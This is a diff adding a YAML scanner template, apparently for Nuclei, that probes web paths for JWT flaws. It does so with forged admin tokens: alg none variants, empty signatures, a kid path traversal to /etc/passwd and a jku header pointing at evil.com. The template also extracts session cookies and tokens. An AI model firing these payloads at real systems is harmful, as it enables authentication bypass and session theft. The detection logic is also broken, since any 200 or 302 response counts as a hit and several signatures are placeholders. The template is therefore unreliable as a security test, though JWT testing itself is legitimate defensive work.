@@ -1,0 +1,138 @@
+id: jwt-vulnerabilities
+
+info:
+  name: JWT Security Vulnerabilities Detection
+  author: m0erbye
+  severity: high
+  description: |
+    Detects common JWT implementation vulnerabilities including algorithm confusion,
+    weak secrets, and insecure configurations.
+  reference:
+    - https://portswigger.net/web-security/jwt
+    - https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/06-Session_Management_Testing/10-Testing_JSON_Web_Tokens
+  tags: jwt,authentication,token,bypass
+  metadata:
+    max-request: 15
+
+http:
+  - raw:
+      # Test 1: Algorithm None attack
+      - |
+        GET {{path}} HTTP/1.1
+        Host: {{Hostname}}
+        Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZG1pbiIsImlhdCI6MTUxNjIzOTAyMn0.
+
+      # Test 2: Algorithm None with "none"
+      - |
+        GET {{path}} HTTP/1.1
+        Host: {{Hostname}}
+        Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJub25lIn0.eyJzdWIiOiJhZG1pbiIsImlhdCI6MTUxNjIzOTAyMn0.
+
+      # Test 3: Algorithm None with "None"
+      - |
+        GET {{path}} HTTP/1.1
+        Host: {{Hostname}}
+        Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJOb25lIn0.eyJzdWIiOiJhZG1pbiIsImlhdCI6MTUxNjIzOTAyMn0.
+
+      # Test 4: Algorithm None with "NONE"
+      - |
+        GET {{path}} HTTP/1.1
+        Host: {{Hostname}}
+        Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJOT05FIn0.eyJzdWIiOiJhZG1pbiIsImlhdCI6MTUxNjIzOTAyMn0.
+
+      # Test 5: Weak secret - common passwords
+      - |
+        GET {{path}} HTTP/1.1
+        Host: {{Hostname}}
+        Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJhZG1pbiIsImlhdCI6MTUxNjIzOTAyMn0.7kFp9-s7wvqbNJxMEYN-r3O_lhqZQHHOT8BLqD-E4x8
+
+      # Test 6: RS256 to HS256 confusion (using public key as HMAC secret)
+      - |
+        GET {{path}} HTTP/1.1
+        Host: {{Hostname}}
+        Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJhZG1pbiIsImlhdCI6MTUxNjIzOTAyMiwiZXhwIjo5OTk5OTk5OTk5fQ.placeholder_signature
+
+      # Test 7: Empty signature
+      - |
+        GET {{path}} HTTP/1.1
+        Host: {{Hostname}}
+        Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJhZG1pbiIsImlhdCI6MTUxNjIzOTAyMn0.
+
+      # Test 8: Modified claims (admin privilege escalation)
+      - |
+        GET {{path}} HTTP/1.1
+        Host: {{Hostname}}
+        Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJhZG1pbiIsInJvbGUiOiJhZG1pbiIsImlzQWRtaW4iOnRydWUsImlhdCI6MTUxNjIzOTAyMn0.8l5SDFqTzqNOE5lDmQZD1qe5C6Zl5xP7yKjQzO-4Cnk
+
+      # Test 9: kid (key ID) path traversal
+      - |
+        GET {{path}} HTTP/1.1
+        Host: {{Hostname}}
+        Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCIsImtpZCI6Ii4uLy4uLy4uL2V0Yy9wYXNzd2QifQ.eyJzdWIiOiJhZG1pbiIsImlhdCI6MTUxNjIzOTAyMn0.placeholder
+
+      # Test 10: jku (JWK Set URL) injection
+      - |
+        GET {{path}} HTTP/1.1
+        Host: {{Hostname}}
+        Authorization: Bearer eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCIsImprdSI6Imh0dHA6Ly9ldmlsLmNvbS9qd2tzLmpzb24ifQ.eyJzdWIiOiJhZG1pbiIsImlhdCI6MTUxNjIzOTAyMn0.placeholder
+
+    payloads:
+      path:
+        - '/'
+        - '/api'
+        - '/admin'
+        - '/dashboard'
+        - '/profile'
+        - '/api/user'
+        - '/api/admin'
+        - '/graphql'
+
+    attack: pitchfork
+    
+    stop-at-first-match: true
+    
+    matchers-condition: or
+    matchers:
+      - type: status
+        status:
+          - 200
+          - 201
+          - 302
+
+      - type: word
+        part: body
+        words:
+          - '"admin"'
+          - '"authenticated":true'
+          - '"success":true'
+          - '"role":"admin"'
+          - 'Welcome admin'
+          - 'Dashboard'
+          - '"token":'
+        condition: or
+
+      - type: word
+        part: header
+        words:
+          - 'Set-Cookie: session'
+          - 'Set-Cookie: token'
+          - 'Set-Cookie: auth'
+        condition: or
+
+      - type: dsl
+        dsl:
+          - 'status_code != 401'
+          - 'status_code != 403'
+        condition: and
+
+    extractors:
+      - type: kval
+        kval:
+          - Set_Cookie
+
+      - type: regex
+        part: body
+        group: 1
+        regex:
+          - '"token":"([^"]+)"'
+          - '"session":"([^"]+)"'
